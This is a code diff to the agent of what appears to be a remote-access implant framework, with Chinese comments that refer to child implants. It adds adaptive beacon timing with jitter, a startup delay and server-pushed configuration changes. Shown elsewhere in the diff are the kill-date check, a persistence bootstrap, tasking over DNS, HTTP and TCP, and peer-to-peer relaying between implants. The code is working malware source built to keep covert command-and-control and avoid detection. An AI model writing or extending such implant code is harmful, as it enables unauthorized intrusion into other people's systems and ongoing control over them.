@@ -10,24 +10,43 @@ import threading
 import time
 
 from .. import __version__
-from ..common.protocol import (MSG_ERROR, MSG_PING, MSG_POLL, MSG_PONG, MSG_REGISTER,
-                               MSG_REGISTER_ACK, MSG_RELAY, MSG_RESULT, MSG_STREAM,
-                               MSG_TASK, derive_psk, envelope)
+from ..common.protocol import (MSG_CONTROL, MSG_ERROR, MSG_EVENT, MSG_PING, MSG_POLL,
+                               MSG_PONG, MSG_REGISTER, MSG_REGISTER_ACK, MSG_RELAY,
+                               MSG_RESULT, MSG_STREAM, MSG_TASK, derive_psk, envelope)
 from . import ops
 from .runtime import cfg_int
 from .executor import Executor
 from .identity import _host_uid, _username
 from .transports import DnsTransport, HttpTransport, TcpTransport
+from .relay_parent import start_relay_parent
+from .rhythm import Rhythm
+from .state import load_state
+from .hotcfg import handle_control
 
 
 class Agent:
     def __init__(self, cfg):
-        self.cfg = cfg
         self.psk = derive_psk(base64.b64decode(cfg["server_pub"]),
                               base64.b64decode(cfg["build_token"]))
+        loaded = load_state(self.psk, cfg.get("build_id", ""))
+        self._state_patch = {k: v for k, v in loaded.items() if not k.startswith("_")}
+        merged = dict(cfg)
+        for k in ("sleep", "jitter", "kill_date", "rhythm"):
+            if k in self._state_patch:
+                merged[k] = self._state_patch[k]
+        cfg = merged
+        self.cfg = cfg
         self.executor = Executor(cfg)
+        self.executor._agent = self
         self.sleep = cfg_int(cfg, "sleep", 5)
         self.jitter = cfg_int(cfg, "jitter", 20)
+        self.rhythm = Rhythm(cfg)
+        self._wake = threading.Event()
+        self._idle = 0
+        self._last_task_ts = time.time()
+        self._cfg_seq = 0
+        self._last_dd_seq = 0
+        self.caps = {"hotcfg", "rhythm"}
         self.mode = cfg.get("mode", "session")
         self.running = True
         self.transport = None
@@ -85,6 +104,9 @@ class Agent:
             # 那种情况下服务端内存里的会话是新建的、host_uid 为空，
             # 只能靠注册包补齐，否则这条会话重启前后 id 派生规则不一致。
             "host_uid": _host_uid().hex(),
+            "caps": sorted(self.caps),
+            "rhythm": self.rhythm.snapshot(),
+            "next": round(max(1.0, self.rhythm.delay(idle_count=self._idle)), 3),
         }
 
     # ------------------------------------------------------------- 运行 --
@@ -92,6 +114,10 @@ class Agent:
         if self.kill_date:
             if time.strftime("%Y-%m-%d") > self.kill_date:
                 return
+        delay = self.rhythm.startup_delay()
+        if delay > 0:
+            self._wake.wait(delay)
+            self._wake.clear()
         self._bootstrap_residency()
         self._start_guard()
         while self.running:
@@ -207,9 +233,15 @@ class Agent:
         th.start()
         # 心跳
         while self.running and th.is_alive():
-            time.sleep(max(1, self.sleep))
+            if time.time() - self._last_task_ts >= self.sleep:
+                self._idle += 1
+            else:
+                self._idle = 0
+            delay = self.rhythm.next_delay(self._idle)
+            self._wake.wait(delay)
+            self._wake.clear()
             try:
-                tr.send_frame(envelope(MSG_PING, {"ts": int(time.time())}))
+                tr.send_frame(envelope(MSG_PING, {"ts": int(time.time()), "next": delay}))
             except Exception:
                 break
 
@@ -226,73 +258,21 @@ class Agent:
         for e in envs:
             self._handle_env(e, push=False)
         while self.running:
-            time.sleep(self._jittered_sleep())
-            envs = tr.roundtrip(envelope(MSG_POLL, {"ts": int(time.time())}))
-            for e in envs:
+            delay = self.rhythm.next_delay(self._idle)
+            self._wake.wait(delay)
+            self._wake.clear()
+            if not self.running:
+                break
+            envs = tr.roundtrip(envelope(MSG_POLL, {
+                "ts": int(time.time()), "next": self.rhythm.next_delay(self._idle)}))
+            got_task = any(isinstance(e, dict) and e.get("t") == MSG_TASK for e in (envs or []))
+            self._idle = 0 if got_task else self._idle + 1
+            for e in (envs or []):
                 self._handle_env(e, push=True)
 
     # ------------------------------------------------------- P2P 父节点 --
     def _start_relay_parent(self, listen_port):
-        """作为父节点监听子植入体的 TCP 连接，把字节流转发给服务端。
-
-        子连接不做任何解密：原始字节流原样封进 MSG_RELAY(data) 上行，
-        服务端在 listeners.serve_relay 里当成一条虚拟 TCP 连接完成握手。
-        这样「父」只是一个字节泵，不接触子会话密钥。
-        """
-        if not listen_port:
-            return None
-
-        def accept_loop():
-            s = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
-            s.setsockopt(socket.SOL_SOCKET, socket.SO_REUSEADDR, 1)
-            try:
-                s.bind(("0.0.0.0", int(listen_port)))
-                s.listen(16)
-            except Exception as exc:
-                if self.cfg.get("debug"):
-                    sys.stderr.write("[agent] relay listen 失败: %s\n" % exc)
-                return
-            while self.running:
-                try:
-                    c, _ = s.accept()
-                except OSError:
-                    return
-                threading.Thread(target=pump_child, args=(c,), daemon=True).start()
-
-        def pump_child(c):
-            rid = "r" + os.urandom(4).hex()
-            self.transport.send_frame(envelope(MSG_RELAY, {
-                "rid": rid, "action": "open"}))
-            self.executor.streams[rid] = c
-
-            def reader():
-                while self.running:
-                    try:
-                        data = c.recv(16384)
-                    except Exception:
-                        break
-                    if not data:
-                        break
-                    try:
-                        self.transport.send_frame(envelope(MSG_RELAY, {
-                            "rid": rid, "action": "data", "data": data}))
-                    except Exception:
-                        break
-                try:
-                    self.transport.send_frame(envelope(MSG_RELAY, {
-                        "rid": rid, "action": "close"}))
-                except Exception:
-                    pass
-                self.executor.streams.pop(rid, None)
-                try:
-                    c.close()
-                except Exception:
-                    pass
-
-            threading.Thread(target=reader, daemon=True).start()
-
-        threading.Thread(target=accept_loop, daemon=True).start()
-        return listen_port
+        return start_relay_parent(self, listen_port)
 
     def _jittered_sleep(self):
         base = max(1, self.sleep)
@@ -336,21 +316,35 @@ class Agent:
             pass
         elif t == MSG_REGISTER_ACK:
             self.registered = True
-            if "sleep" in env["b"]:
-                # 服务端下发的 sleep 必须校验：它是后续 _backoff 的基数，
-                # 被写成字符串或负数会让重连退避失效（甚至负数 sleep 抛
-                # ValueError 直接打死循环）。非法值保持原值不动。
-                try:
-                    v = int(env["b"]["sleep"])
-                    if v > 0:
-                        self.sleep = v
-                except (TypeError, ValueError):
-                    pass
+            for k in ("sleep", "jitter"):
+                if k in env["b"]:
+                    try:
+                        v = int(env["b"][k])
+                        if k == "sleep" and v > 0:
+                            self.sleep = v
+                        if k == "jitter" and 0 <= v <= 90:
+                            self.jitter = v
+                    except (TypeError, ValueError):
+                        pass
+            self.rhythm.update(sleep=self.sleep, jitter=self.jitter)
+            if isinstance(env["b"].get("rhythm"), dict):
+                self.cfg["rhythm"] = env["b"]["rhythm"]
+                self.rhythm = Rhythm(dict(self.cfg, sleep=self.sleep, jitter=self.jitter),
+                                     rng=self.rhythm._rng, clock=self.rhythm._clock)
         elif t == MSG_ERROR:
             if self.cfg.get("debug"):
                 sys.stderr.write("[agent] server: %s\n" % env["b"].get("msg"))
         elif t == MSG_RELAY:
             self._handle_relay(env["b"])
+        elif t == MSG_CONTROL:
+            self._handle_control(env["b"])
+
+    def _handle_control(self, body):
+        try:
+            handle_control(self, body)
+        except Exception as exc:
+            if self.cfg.get("debug"):
+                sys.stderr.write("[agent] control: %r\n" % exc)
 
     # ------------------------------------------------------- P2P 子节点 --
     def _handle_relay(self, body):
@@ -371,6 +365,8 @@ class Agent:
             self.executor.streams.pop(rid, None)
 
     def _exec_task(self, task):
+        self._idle = 0
+        self._last_task_ts = time.time()
         tid = task.get("id")
         cmd = task.get("cmd")
         args = task.get("args") or {}
